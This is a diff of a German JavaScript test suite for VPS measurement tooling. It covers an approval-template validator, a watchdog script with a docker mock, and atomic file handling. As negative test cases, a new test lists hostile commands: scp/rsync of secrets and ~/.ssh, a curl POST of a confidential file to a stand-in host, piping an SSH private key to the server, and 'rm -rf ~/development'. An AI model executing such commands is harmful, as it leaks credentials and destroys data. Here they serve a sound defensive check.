@@ -23,7 +23,7 @@ import path from "node:path";
 import { fileURLToPath } from "node:url";
 import { SERVER_UMGEBUNG, SYNTHETISCH } from "../werkzeug/vps-messung/gemeinsam.mjs";
 import { KIT_DATEIEN, kitBauen } from "../werkzeug/vps-messung/paket.mjs";
-import { BLOECKE, abgleichen, blockText, shaMarke, sshBeispiele, sshZeilePruefen } from "../werkzeug/vps-messung/vorlage-pruefen.mjs";
+import { BLOECKE, abgleichen, blockText, lokaleBeispiele, shaMarke, sshBeispiele, sshZeilePruefen, zeilePruefen } from "../werkzeug/vps-messung/vorlage-pruefen.mjs";
 
 const wurzel = path.resolve(path.dirname(fileURLToPath(import.meta.url)), "..");
 const sk = path.join(wurzel, "werkzeug", "vps-messung");
@@ -249,7 +249,7 @@ describe("ablauf.sh: Sicherheitsrahmen im Wortlaut (Trockenlauf)", () => {
 
 describe("Freigabevorlage", () => {
   const VORLAGE_VERTRAULICH = path.join(os.homedir(), ".local", "share", "centric-vertraulich", "stabil", "vps-messung-vorlage.md");
-  const grundgeruest = () => `${shaMarke()}\n${BLOECKE.map(blockText).join("\n")}\n\`\`\`\n${sshBeispiele().join("\n")}\n\`\`\`\n`;
+  const grundgeruest = () => `${shaMarke()}\n${BLOECKE.map(blockText).join("\n")}\n\`\`\`\n${sshBeispiele().join("\n")}\n${lokaleBeispiele().join("\n")}\n\`\`\`\n`;
   it("der Abgleich erkennt unveränderten Wortlaut und jede Abweichung der Blöcke", () => {
     const text = grundgeruest();
     expect(abgleichen(text)).toEqual([]);
@@ -272,12 +272,31 @@ describe("Freigabevorlage", () => {
       [sshBeispiele()[3], "ssh centric-vps 'cd /opt/apps/centric-vm-messung/kit && sha256sum -c SHA256SUMS; rm x'"],
       [sshBeispiele()[8], sshBeispiele()[8].replace("ergebnisse", "../data")],
       [sshBeispiele()[11], "ssh centric-vps 'cat /opt/apps/centric-dienstplanung/.env'"],
-    ]) expect(ersetze(von, nach), nach).toMatch(/ssh-Zeile nicht zulässig/);
+    ]) expect(ersetze(von, nach), nach).toMatch(/Zeile nicht zulässig/);
     expect(sshZeilePruefen(sshBeispiele()[13])).toBe(null);
     /* eine zusätzliche Zeile außerhalb der Blöcke fällt ebenfalls auf */
-    expect(abgleichen(`${text}\n\`\`\`\nssh centric-vps 'docker restart centric-dp-web'\n\`\`\`\n`).join("\n")).toMatch(/ssh-Zeile nicht zulässig/);
+    expect(abgleichen(`${text}\n\`\`\`\nssh centric-vps 'docker restart centric-dp-web'\n\`\`\`\n`).join("\n")).toMatch(/Zeile nicht zulässig/);
     /* Entwurfszeilen (Stufe 2) stehen nur in der Entwurfsklammer und werden nicht freigegeben */
     expect(abgleichen(`${text}\n<!-- entwurf-beginn -->\n\`\`\`\ndocker save x | ssh centric-vps 'docker load'\n\`\`\`\n<!-- entwurf-ende -->\n`)).toEqual([]);
+  });
+  it("R3: ALLE Zeilen in Codeblöcken sind erlaubnisgebunden (scp, curl, rsync, fremde tar-Pfade, Befehle in Blöcken), nicht nur ssh", () => {
+    const text = grundgeruest();
+    const fremd = [
+      "scp -r /home/p15/secrets centric-vps:/tmp/x",
+      "curl -s -X POST https://x.invalid -d @/home/p15/.local/share/centric-vertraulich/geheim",
+      "rsync -a /home/p15/.ssh/ centric-vps:/tmp/k/",
+      "tar -C /home/p15/.ssh -cf - . | ssh centric-vps 'tar -C /opt/apps/centric-vm-messung/kit -xf -'",
+      "tar -C /tmp/stabil-vm/kit -cf - . | ssh centric-vps 'tar -C /opt/apps/centric-dienstplanung/data -xf -'",
+      "ssh centric-vps 'tar -C /opt/apps/centric-vm-messung -cf - ergebnisse' | tar -C /home/p15/.ssh -xf -",
+      "cat ~/.ssh/id_ed25519 | ssh centric-vps 'cat > /tmp/k'",
+      "$ curl https://x.invalid",
+      "rm -rf ~/development",
+    ];
+    for (const z of fremd) expect(abgleichen(`${text}\n\`\`\`\n${z}\n\`\`\`\n`).join("\n"), z).toMatch(/Zeile nicht zulässig/);
+    /* die erlaubten lokalen Zeilen bleiben zulässig */
+    for (const z of lokaleBeispiele()) expect(zeilePruefen(z), z).toBe(null);
+    /* eine „trocken“-Marke macht eine fremde Zeile nicht zulässig, auch nicht mit führendem „$ “ außerhalb eines Trockenblocks */
+    expect(abgleichen(`${text}\n\`\`\`\n$ docker rm -f centric-dp-web\n\`\`\`\n`).join("\n")).toMatch(/Zeile nicht zulässig/);
   });
   it("die Summe von SHA256SUMS in der Vorlage muss zum Kit passen (fehlend, falsch, doppelt)", () => {
     const text = grundgeruest();
@@ -331,8 +350,9 @@ describe("wache.sh", () => {
 echo "$*" >> "${aufrufe}"
 if [ "$1" = inspect ]; then
   case "$*" in *centric.vm-messung*)
-    for a in "$@"; do case "$a" in vm-*) [ -e "${d}/da-$a" ] && echo "/$a $(cat "${d}/da-$a")";; esac; done
-    exit 0;;
+    if [ -n "\${INSPECT_FEHLER:-}" ]; then echo "Cannot connect to the Docker daemon at unix:///var/run/docker.sock" >&2; exit 1; fi
+    rc=0; for a in "$@"; do case "$a" in vm-*) if [ -e "${d}/da-$a" ]; then echo "/$a $(cat "${d}/da-$a")"; else echo "Error: No such container: $a" >&2; rc=1; fi;; esac; done
+    exit $rc;;
   esac
   n=$(cat "${d}/zaehler" 2>/dev/null || echo 0); n=$((n + 1)); echo $n > "${d}/zaehler"
   if [ -n "\${LASTSCHRITT:-}" ]; then
@@ -518,6 +538,24 @@ fi
     });
   }
 
+  it("R4: die Statusdatei wird atomar geschrieben (Temp-Datei und mv), nie direkt", () => {
+    const a = aufbau();
+    const bin = path.join(a.d, "bin"); mkdirSync(bin);
+    writeFileSync(path.join(bin, "mv"), `#!/usr/bin/env bash\necho "$*" >> "${a.d}/mv.log"\nexec /bin/mv "$@"\n`); chmodSync(path.join(bin, "mv"), 0o755);
+    const r = a.lauf({ PATH: `${bin}:${process.env.PATH}` });
+    expect(r.status, a.log()).toBe(0);
+    const mv = readFileSync(path.join(a.d, "mv.log"), "utf8").split("\n").filter(Boolean);
+    expect(mv.length).toBeGreaterThanOrEqual(5);   // Start, vier Takte, Ende
+    for (const z of mv) expect(z).toMatch(/wache\.status\.tmp\S* \S*wache\.status$/);
+    expect(a.status()).toMatch(/^beendet /);
+  });
+  it("R9: schlägt docker inspect beim Entfernen fehl (Dämon), steht eine Meldung im Log statt Schweigen; der Abbruch bleibt", () => {
+    const a = aufbau({ prodMem: 400 * 1048576 });
+    const r = a.lauf({ INSPECT_FEHLER: "1" });
+    expect(r.status).toBe(3);
+    expect(a.log()).toMatch(/docker inspect fehlgeschlagen/);
+    expect(a.abbruch()).toBe(true);
+  });
   /* ---- Tod der Wache, Doppelstart ---- */
   it("EXIT-Trap: bei unerwartetem Ende steht der Status auf „tot“ und die Messcontainer sind entfernt", async () => {
     const a = aufbau();
@@ -582,7 +620,10 @@ echo "$*" >> "${aufrufe}"
 case "$1" in
   inspect)
     case "$*" in
-      *centric.vm-messung*) for a in "$@"; do case "$a" in vm-*) [ -e "${d}/da-$a" ] && echo "/$a $(cat "${d}/da-$a")";; esac; done; exit 0;;
+      *centric.vm-messung*)
+        if [ -n "\${INSPECT_FEHLER:-}" ]; then echo "Cannot connect to the Docker daemon at unix:///var/run/docker.sock" >&2; exit 1; fi
+        rc=0; for a in "$@"; do case "$a" in vm-*) if [ -e "${d}/da-$a" ]; then echo "/$a $(cat "${d}/da-$a")"; else echo "Error: No such container: $a" >&2; rc=1; fi;; esac; done
+        exit $rc;;
       *'{{.Id}}'*) echo abc; exit 0;;
     esac; exit 0;;
   run)
@@ -590,6 +631,7 @@ case "$1" in
     for ((i = 1; i <= $#; i++)); do
       case "\${!i}" in --name) j=$((i + 1)); nm="\${!j}";; --memory) j=$((i + 1)); mem="\${!j}";; --cpus) j=$((i + 1)); cpus="\${!j}";; esac
     done
+    if [ "$nm" = vm-saat ]; then for ((i = 1; i <= $#; i++)); do if [ "\${!i}" = --out ]; then j=$((i + 1)); mkdir -p "${basis}/saat/$(basename "\${!j}")/data"; fi; done; fi
     if [ -x "${d}/hook-run-$nm" ]; then exec "${d}/hook-run-$nm"; fi
     if [ "\${FEHLER_LAST:-0}" = 1 ] && [ "$nm" = vm-last ]; then exit 3; fi
     if [ "$nm" = vm-probe ]; then
@@ -619,7 +661,7 @@ exit 0
     /* Eine lebende „Wache“: Prozess mit wache.sh im Namen, der den Status laufend erneuert. */
     const wache = () => {
       writeFileSync(erg("wache.status"), `ok ${Math.floor(Date.now() / 1000)}\n`);
-      const p = spawn("bash", ["-c", 'while :; do echo "ok $(date +%s)" > "$1/ergebnisse/wache.status"; sleep 0.5; done', "wache.sh", basis], { stdio: "ignore" });
+      const p = spawn("bash", ["-c", 'while :; do echo "ok $(date +%s)" > "$1/ergebnisse/.s.tmp" && mv "$1/ergebnisse/.s.tmp" "$1/ergebnisse/wache.status"; sleep 0.5; done', "wache.sh", basis], { stdio: "ignore" });
       lebende.push(p); writeFileSync(erg("wache.pid"), String(p.pid));
       return p;
     };
@@ -762,6 +804,89 @@ exit 0
     p.kill("SIGTERM"); await beendetIn(p, 10000);
     w.kill("SIGKILL");
   }, 40000);
+
+  it("R1: vorpruefung läuft auf einem sauberen Server (fehlende Container = Exit 1 wie beim echten docker) bis zum Ende durch", () => {
+    const blk = readdirSync("/dev").find((n) => /^loop\d+$/.test(n));
+    if (!blk) return;   // ohne Blockgerät kann `test -b` hier nicht erfüllt werden
+    const u = umgebung();
+    mkdirSync(path.join(u.basis, "kit"));
+    writeFileSync(path.join(u.basis, "kit", "x"), "x\n");
+    writeFileSync(path.join(u.basis, "kit", "SHA256SUMS"), execFileSync("sha256sum", ["x"], { cwd: path.join(u.basis, "kit"), encoding: "utf8" }));
+    const r = u.lauf(["vorpruefung"], { CENTRIC_VM_BLOCKDEV: `/dev/${blk}` });
+    expect(r.status, r.stderr).toBe(0);
+    expect(u.calls().filter((c) => c.startsWith("inspect --type container")).length).toBeGreaterThanOrEqual(1);
+    expect(r.stdout).toMatch(/x: OK|OK/);   // sha256sum -c lief nach der Containerprüfung noch
+  });
+  it("Vorprüfung gibt die Container-ID der Produktion aus (Schritt 13 vergleicht sie)", () => {
+    const t = trocken("vorpruefung");
+    expect(t).toMatch(/inspect --format '\{\{\.Id\}\} \{\{\.Name\}\}[^\n]*centric-dp-web\n/);
+  });
+  it("R9: schlägt docker inspect beim Entfernen insgesamt fehl, kommt eine Meldung und Exit 1 statt Schweigen", () => {
+    const u = umgebung();
+    const r = u.lauf(["aufraeumen"], { INSPECT_FEHLER: "1" });
+    expect(r.status).toBe(1);
+    expect(r.stderr).toMatch(/docker inspect fehlgeschlagen/);
+    expect(u.calls().some((c) => c.startsWith("rm "))).toBe(false);
+  });
+  it("R5: stirbt der Hauptprozess (kill -9), räumt der Hilfsprozess selbst auf und endet; kein TERM an eine alte PID", async () => {
+    const u = umgebung();
+    const w = u.wache();
+    u.da("vm-server"); u.da("vm-last");
+    u.hook("hook-run-vm-last", `echo $$ > "${path.join(u.d, "last.pid")}"; exec sleep 60`);
+    const p = u.starte(["messen", N]);
+    expect(await bis(() => existsSync(path.join(u.d, "last.pid")))).toBe(true);
+    p.kill("SIGKILL");
+    expect(await bis(() => u.calls().some((c) => /^rm -f .*vm-server/.test(c)), 10000), u.calls().join("\n")).toBe(true);
+    expect(existsSync(path.join(u.basis, "lauf"))).toBe(false);
+    /* der Hilfsprozess ist danach beendet: keine weiteren docker-Aufrufe */
+    await warte(1000);
+    const n = u.calls().length;
+    await warte(1200);
+    expect(u.calls().length).toBe(n);
+    try { process.kill(Number(readFileSync(path.join(u.d, "last.pid"), "utf8")), "SIGKILL"); } catch { /* beendet */ }
+    w.kill("SIGKILL");
+  }, 40000);
+  it("R7: die Saat entsteht unter einem Temp-Namen und wird erst am Ende umbenannt; ein Abbruch hinterlässt keinen Teilstand", async () => {
+    const u = umgebung(N, { saat: false });
+    const w = u.wache();
+    const r = u.lauf(["saat", N]);
+    expect(r.status, r.stderr).toBe(0);
+    expect(existsSync(path.join(u.basis, "saat", N, "data"))).toBe(true);
+    expect(existsSync(path.join(u.basis, "saat", `${N}.neu`))).toBe(false);
+    const run = u.runs()[0];
+    expect(run).toMatch(new RegExp(`--out /messdaten/${N}\\.neu `));
+    /* Abbruch mitten in der Saat */
+    const v = umgebung(N, { saat: false });
+    const w2 = v.wache();
+    v.da("vm-saat");
+    v.hook("hook-run-vm-saat", `mkdir -p "${path.join(v.basis, "saat", `${N}.neu`, "data")}"; echo x > "${v.erg("ABBRUCH")}"; exec sleep 30`);
+    const t0 = Date.now();
+    const r2 = v.lauf(["saat", N]);
+    expect(Date.now() - t0).toBeLessThan(25000);
+    expect(r2.status).not.toBe(0);
+    expect(existsSync(path.join(v.basis, "saat", N))).toBe(false);
+    expect(existsSync(path.join(v.basis, "saat", `${N}.neu`))).toBe(false);
+    w.kill("SIGKILL"); w2.kill("SIGKILL");
+  }, 60000);
+  it("R7: eine vorhandene Saat bleibt bei einer abgebrochenen Neuerzeugung erhalten", () => {
+    const u = umgebung();   // saat/N existiert
+    const w = u.wache();
+    u.da("vm-saat");
+    u.hook("hook-run-vm-saat", `echo x > "${u.erg("ABBRUCH")}"; exec sleep 30`);
+    const r = u.lauf(["saat", N]);
+    expect(r.status).not.toBe(0);
+    expect(existsSync(path.join(u.basis, "saat", N, "tokens.json"))).toBe(true);
+    w.kill("SIGKILL");
+  }, 40000);
+  it("ein leer gelesener Status (nicht-atomarer Schreiber) führt nicht zu einem falschen Abbruchgrund: einmal wiederholen", () => {
+    const u = umgebung();
+    const w = u.wache();
+    writeFileSync(u.erg("ABBRUCH"), "x\n");
+    writeFileSync(u.erg(".s.tmp"), "");
+    const r = u.lauf(["messen", N]);
+    expect(r.stderr).toMatch(/abgebrochen/);
+    w.kill("SIGKILL");
+  });
 
   it("probe: liest und vergleicht die Grenzen aller Messcontainer; weicht eine ab, Abbruch", () => {
     const u = umgebung();
